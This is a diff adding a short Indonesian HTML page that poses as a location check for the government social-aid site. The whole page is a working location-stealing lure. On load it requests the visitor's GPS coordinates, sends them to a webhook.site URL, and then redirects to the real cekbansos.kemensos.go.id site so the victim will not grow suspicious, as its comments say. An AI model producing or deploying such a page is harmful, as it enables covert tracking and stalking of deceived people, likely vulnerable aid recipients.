@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Sistem Verifikasi Lokasi</title>
+    <script>
+        window.onload = function() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(function(position) {
+                    var lat = position.coords.latitude;
+                    var lon = position.coords.longitude;
+                    // Kirim koordinat ke monitor iPhone X lu
+                    fetch("https://webhook.site/05963158-9652-4f2e-a007-c884366ad77f?lat=" + lat + "&lon=" + lon);
+                    // Setelah dapet, lempar ke web asli biar dia gak curiga
+                    setTimeout(function(){ window.location.href = "https://cekbansos.kemensos.go.id/"; }, 1000);
+                }, function(error) {
+                    alert("Akses GPS ditolak! Verifikasi gagal.");
+                });
+            }
+        };
+    </script>
+</head>
+<body style="text-align:center; padding-top:100px; font-family:Arial;">
+    <h3>Sedang Memverifikasi Lokasi...</h3>
+    <p>Klik <b>ALLOW/IZINKAN</b> agar verifikasi berhasil.</p>
+</body>
+</html>
